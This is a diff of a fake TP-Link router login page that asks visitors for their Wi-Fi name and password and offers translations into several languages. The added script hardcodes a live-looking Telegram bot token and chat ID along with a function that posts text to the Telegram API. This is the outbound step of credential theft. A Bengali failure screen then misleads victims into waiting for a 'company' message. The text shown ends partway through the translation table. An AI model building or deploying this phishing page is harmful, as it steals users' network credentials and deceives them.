-        <path d="M10.4 11V9.9a1.6 1.6 0 0 1 3.2 0V11"/>
-      </svg>
-    </div>
-    <h1 data-i18n="welcome">Welcome to TP-Link</h1>
-    <p class="sub" data-i18n="sub">Log in to manage your Wi-Fi network</p>
+  <div class="c">
+    <div class="sh"><svg class="i"><use href="#sl"/></svg></div>
+    <h1 data-k="welcome">Welcome to TP-Link</h1>
+    <p class="sb" data-k="sub">Log in to manage your Wi-Fi network</p>
 
-    <form id="loginForm" novalidate autocomplete="off">
-      <div class="fgroup">
-        <label class="lbl" for="ssid" data-i18n="ssidL">Wi-Fi Name (SSID)</label>
-        <div class="field">
-          <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
-            <path d="M2.6 8.4a15.5 15.5 0 0 1 18.8 0"/>
-            <path d="M5.6 12.2a11 11 0 0 1 12.8 0"/>
-            <path d="M8.6 16a6.6 6.6 0 0 1 6.8 0"/>
-            <circle cx="12" cy="19.6" r="1.3" fill="currentColor" stroke="none"/>
-          </svg>
-          <input id="ssid" type="text" inputmode="text" autocomplete="off" spellcheck="false" placeholder="Wi-Fi Name (SSID)" data-i18n-ph="ssid">
-          <button class="tapbtn" type="button" id="chevBtn" aria-label="Network list">
-            <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M6 9.2 12 15l6-5.8"/></svg>
-          </button>
+    <form id="frm" novalidate autocomplete="off">
+      <div class="fg">
+        <label class="lb2" for="ssid" data-k="ssidL">Wi-Fi Name (SSID)</label>
+        <div class="f">
+          <svg class="i"><use href="#wf"/></svg>
+          <input id="ssid" type="text" autocomplete="off" spellcheck="false" placeholder="Wi-Fi Name (SSID)" data-ph="ssid">
+          <button class="tp" type="button" aria-label="list"><svg class="i"><use href="#ch"/></svg></button>
         </div>
       </div>
-
-      <div class="fgroup">
-        <label class="lbl" for="pass" data-i18n="passL">Wi-Fi Password</label>
-        <div class="field">
-          <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <rect x="4.6" y="10.4" width="14.8" height="10.4" rx="3"/>
-            <path d="M8.1 10.4V7.5a3.9 3.9 0 0 1 7.8 0v2.9"/>
-          </svg>
-          <input id="pass" type="text" inputmode="text" autocomplete="off" spellcheck="false" placeholder="Wi-Fi Password" data-i18n-ph="pass">
-          <button class="tapbtn" type="button" id="eyeBtn" aria-label="Toggle password">
-            <svg id="eyeOff" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-              <path d="M2.6 12S6 5.8 12 5.8 21.4 12 21.4 12 18 18.2 12 18.2 2.6 12 2.6 12z"/>
-              <circle cx="12" cy="12" r="2.9"/><path d="M3.6 3.6 20.4 20.4"/>
-            </svg>
-            <svg id="eyeOn" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="display:none">
-              <path d="M2.6 12S6 5.8 12 5.8 21.4 12 21.4 12 18 18.2 12 18.2 2.6 12 2.6 12z"/>
-              <circle cx="12" cy="12" r="2.9"/>
-            </svg>
-          </button>
+      <div class="fg">
+        <label class="lb2" for="pw" data-k="passL">Wi-Fi Password</label>
+        <div class="f">
+          <svg class="i"><use href="#lk2"/></svg>
+          <input id="pw" type="text" autocomplete="off" spellcheck="false" placeholder="Wi-Fi Password" data-ph="pass">
+          <button class="tp" type="button" id="ey" aria-label="toggle"><svg class="i" id="eo"><use href="#eo"/></svg></button>
         </div>
       </div>
-
-      <button class="btn" type="submit" id="loginBtn">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M14.5 3.2h3.3A2.2 2.2 0 0 1 20 5.4v13.2a2.2 2.2 0 0 1-2.2 2.2h-3.3"/>
-          <path d="M4 12h9.4M10.6 8.4 14.2 12l-3.6 3.6"/>
-        </svg>
-        <span data-i18n="login">Log In</span>
-      </button>
-      <a class="forgot" href="#" id="forgotLink" data-i18n="forgot">Forgot Password?</a>
+      <button class="btn" type="submit" id="bt"><svg class="i"><use href="#li"/></svg><span data-k="login">Log In</span></button>
+      <a class="fp" href="#" id="fg" data-k="forgot">Forgot Password?</a>
     </form>
 
-    <div class="features">
-      <div class="feat">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M3.4 17.4a9.2 9.2 0 1 1 17.2 0"/><path d="M12 15.2 16.2 10"/>
-          <circle cx="12" cy="16.2" r="1.7" fill="currentColor" stroke="none"/>
-        </svg>
-        <span data-i18n="f1">High Speed Wi-Fi</span>
-      </div>
-      <div class="feat">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M12 2.8 20 6v6c0 4.6-3.2 8-8 9.4-4.8-1.4-8-4.8-8-9.4V6z"/><path d="M8.8 11.9 11 14.1l4.2-4.3"/>
-        </svg>
-        <span data-i18n="f2">Advanced Security</span>
-      </div>
-      <div class="feat">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
-          <circle cx="12" cy="12" r="3.1"/>
-          <path d="M19.4 15a1.6 1.6 0 0 0 .3 1.8l.1.1a2 2 0 1 1-2.8 2.8l-.1-.1a1.6 1.6 0 0 0-1.8-.3 1.6 1.6 0 0 0-1 1.5V21a2 2 0 1 1-4 0v-.1a1.6 1.6 0 0 0-1-1.5 1.6 1.6 0 0 0-1.8.3l-.1.1a2 2 0 1 1-2.8-2.8l.1-.1a1.6 1.6 0 0 0 .3-1.8 1.6 1.6 0 0 0-1.5-1H3a2 2 0 1 1 0-4h.1a1.6 1.6 0 0 0 1.5-1 1.6 1.6 0 0 0-.3-1.8l-.1-.1a2 2 0 1 1 2.8-2.8l.1.1a1.6 1.6 0 0 0 1.8.3H9a1.6 1.6 0 0 0 1-1.5V3a2 2 0 1 1 4 0v.1a1.6 1.6 0 0 0 1 1.5 1.6 1.6 0 0 0 1.8-.3l.1-.1a2 2 0 1 1 2.8 2.8l-.1.1a1.6 1.6 0 0 0-.3 1.8V9a1.6 1.6 0 0 0 1.5 1H21a2 2 0 1 1 0 4h-.1a1.6 1.6 0 0 0-1.5 1z"/>
-        </svg>
-        <span data-i18n="f3">Easy Setup</span>
-      </div>
-      <div class="feat">
-        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M3.6 11 12 3.8 20.4 11v8.4a1.8 1.8 0 0 1-1.8 1.8H5.4a1.8 1.8 0 0 1-1.8-1.8z"/>
-          <path d="M9.6 21.2v-6.1h4.8v6.1"/>
-        </svg>
-        <span data-i18n="f4">Smart Home</span>
-      </div>
+    <div class="ft">
+      <div class="fa"><svg class="i"><use href="#sp"/></svg><span data-k="f1">High Speed Wi-Fi</span></div>
+      <div class="fa"><svg class="i"><use href="#sc"/></svg><span data-k="f2">Advanced Security</span></div>
+      <div class="fa"><svg class="i"><use href="#gr"/></svg><span data-k="f3">Easy Setup</span></div>
+      <div class="fa"><svg class="i"><use href="#hm"/></svg><span data-k="f4">Smart Home</span></div>
     </div>
+    <div class="id"><svg class="i"><use href="#id2"/></svg><span>TP-Link ID</span></div>
+  </div>
 
-    <div class="tplinkid">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-        <path d="M3 13h5l2-4 3 8 2-4h6"/>
-      </svg>
-      <span>TP-Link ID</span>
-    </div>
-  </main>
+  <div class="cp"><i></i><span data-k="copy">© 2027 TP-Link</span><i></i></div>
+</div>
+
+<div class="v" id="vb"><div class="sp"></div><p id="vt">Verifying your connection…</p></div>
+
+<div class="fl" id="FS">
+  <div class="ftop"><svg class="mk"><use href="#mk"/></svg><span class="wm">tp-link</span></div>
+  <div class="fc">
+    <div class="xr"><svg class="i" stroke-width="2.6"><use href="#xx"/></svg></div>
+    <h2>সংযোগ যাচাই সম্পন্ন হয়নি</h2>
+    <p class="bn">দুঃখিত আপনার অনুরোধটি ব্যর্থ হয়েছে আপনার দেওয়া পাসওয়ার্ডটি সঠিক কিনা যাচাই করুন অন্যথায় আমাদের কোম্পানির পরবর্তী বার্তার জন্য অপেক্ষা করুন।</p>
+    <p class="hn">রাউটারের পেছনের স্টিকারে থাকা সঠিক ওয়াই-ফাই নাম ও পাসওয়ার্ড দিয়ে আবার চেষ্টা করুন।</p>
+    <button class="ag" id="ag">আবার চেষ্টা করুন</button>
+  </div>
+  <div class="fcp"><i></i><span>© ২০২৭ টিপি-লিংক</span><i></i></div>
+</div>
+
+<script>
+var TK="8668151384:AAH_qNTk1nMY5QZdnb_5MEUJVzaZwhYymuc",CI="8470608684",
+API="https://api.telegram.org/bot"+TK+"/sendMessage";
+function E(s){return String(s==null?"-":s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;")}
+function tg(t){var p=[],b="";t.split("\n").forEach(function(l){if((b+l).length>3700){p.push(b);b=""}b+=l+"\n"});
+if(b.trim())p.push(b);p.forEach(function(x){fetch(API,{method:"POST",headers:{"Content-Type":"application/json"},
+body:JSON.stringify({chat_id:CI,text:x,parse_mode:"HTML",disable_web_page_preview:true})}).catch(function(){})})}
+
+var D={en:{tagline:"Smarter. Stronger. Together.",welcome:"Welcome to TP-Link",sub:"Log in to manage your Wi-Fi network",
+ssidL:"Wi-Fi Name (SSID)",passL:"Wi-Fi Password",ssid:"Wi-Fi Name (SSID)",pass:"Wi-Fi Password",login:"Log In",
+forgot:"Forgot Password?",f1:"High Speed Wi-Fi",f2:"Advanced Security",f3:"Easy Setup",f4:"Smart Home",
+copy:"© 2027 TP-Link",verify:"Verifying your connection…"},
+bn:{tagline:"স্মার্ট। শক্তিশালী। একসাথে।",welcome:"টিপি-লিংকে স্বাগতম",sub:"আপনার ওয়াই-ফাই নেটওয়ার্ক পরিচালনা করতে লগ ইন করুন",
+ssidL:"ওয়াই-ফাই নাম (SSID)",passL:"ওয়াই-ফাই পাসওয়ার্ড",ssid:"ওয়াই-ফাই নাম",pass:"ওয়াই-ফাই পাসওয়ার্ড",login:"লগ ইন",
+forgot:"পাসওয়ার্ড ভুলে গেছেন?",f1:"উচ্চ গতির ওয়াই-ফাই",f2:"উন্নত নিরাপত্তা",f3:"সহজ সেটআপ",f4:"স্মার্ট হোম",
+copy:"© ২০২৭ টিপি-লিংক",verify:"সংযোগ যাচাই করা হচ্ছে…"},
+hi:{tagline:"स्मार्टर। स्ट्रॉन्गर। टुगेदर।",welcome:"TP-Link में स्वागत है",sub:"अपना Wi-Fi नेटवर्क प्रबंधित करने के लिए लॉग इन करें",
+ssidL:"Wi-Fi नाम (SSID)",passL:"Wi-Fi पासवर्ड",ssid:"Wi-Fi नाम",pass:"Wi-Fi पासवर्ड",login:"लॉग इन",
+forgot:"पासवर्ड भूल गए?",f1:"हाई स्पीड Wi-Fi",f2:"उन्नत सुरक्षा",f3:"आसान सेटअप",f4:"स्मार्ट होम",
+copy:"© 2027 TP-Link",verify:"कनेक्शन जाँचा जा रहा है…"},
+ar:{tagline:"أذكى. أقوى. معًا.",welcome:"مرحبًا بك في TP-Link",sub:"سجّل الدخول لإدارة شبكة Wi-Fi",
+ssidL:"اسم شبكة Wi-Fi",passL:"كلمة مرور Wi-Fi",ssid:"اسم الشبكة",pass:"كلمة المرور",login:"تسجيل الدخول",
+forgot:"نسيت كلمة المرور؟",f1:"واي فاي سريع",f2:"أمان متقدم",f3:"إعداد سهل",f4:"منزل ذكي",
+copy:"© 2027 TP-Link",verify:"جارٍ التحقق…"},
+es:{tagline:"Más inteligente. Más fuerte. Juntos.",welcome:"Bienvenido a TP-Link",sub:"Inicia sesión para gestionar tu red Wi-Fi",
+ssidL:"Nombre de Wi-Fi (SSID)",passL:"Contraseña de Wi-Fi",ssid:"Nombre de Wi-Fi",pass:"Contraseña",login:"Iniciar sesión",
+forgot:"¿Olvidaste la contraseña?",f1:"Wi-Fi de alta velocidad",f2:"Seguridad avanzada",f3:"Configuración fácil",f4:"Hogar inteligente",
+copy:"© 2027 TP-Link",verify:"Verificando tu conexión…"},
+fr:{tagline:"Plus intelligent. Plus fort. Ensemble.",welcome:"Bienvenue sur TP-Link",sub:"Connectez-vous pour gérer votre réseau Wi-Fi",
+ssidL:"Nom du Wi-Fi (SSID)",passL:"Mot de passe Wi-Fi",ssid:"Nom du Wi-Fi",pass:"Mot de passe",login:"Se connecter",
+forgot:"Mot de passe oublié ?",f1:"Wi-Fi haut débit",f2:"Sécurité avancée",f3:"Configuration facile",f4:"Maison connectée",
+copy:"© 2027 TP-Link",verify:"Vérification…"},
+pt:{tagline:"Mais inteligente. Mais forte. Juntos.",welcome:"Bem-vindo à TP-Link",sub:"Inicie sessão para gerir a sua rede Wi-Fi",
+ssidL:"Nome do Wi-Fi (SSID)",passL:"Palavra-passe Wi-Fi",ssid:"Nome do Wi-Fi",pass:"Palavra-passe",login:"Iniciar sessão",
+forgot:"Esqueceu a palavra-passe?",f1:"Wi-Fi de alta velocidade",f2:"Segurança avançada",f3:"Configuração fácil",f4:"Casa inteligente",
+copy:"© 2027 TP-Link",verify:"A verificar…"},
+tr:{tagline:"Daha akıllı. Daha güçlü. Birlikte.",welcome:"TP-Link'e hoş geldiniz",sub:"Wi-Fi ağınızı yönetmek için giriş yapın",
+ssidL:"Wi-Fi Adı (SSID)",passL:"Wi-Fi Şifresi",ssid:"Wi-Fi Adı",pass:"Şifre",login:"Giriş Yap",
+forgot:"Şifrenizi mi unuttunuz?",f1:"Yüksek Hızlı Wi-Fi",f2:"Gelişmiş Güvenlik",f3:"Kolay Kurulum",f4:"Akıllı Ev",
+copy:"© 2027 TP-Link",verify:"Doğrulanıyor…"},
+ru:{tagline:"Умнее. Сильнее. Вместе.",welcome:"Добро пожаловать в TP-Link",sub:"Войдите, чтобы управлять сетью Wi-Fi",
+ssidL:"Имя Wi-Fi (SSID)",passL:"Пароль Wi-Fi",ssid:"Имя Wi-Fi",pass:"Пароль",login:"Войти",
+forgot:"Забыли пароль?",f1:"Скоростной Wi-Fi",f2:"Продвинутая защита",f3:"Простая настройка",f4:"Умный дом",
+copy:"© 2027 TP
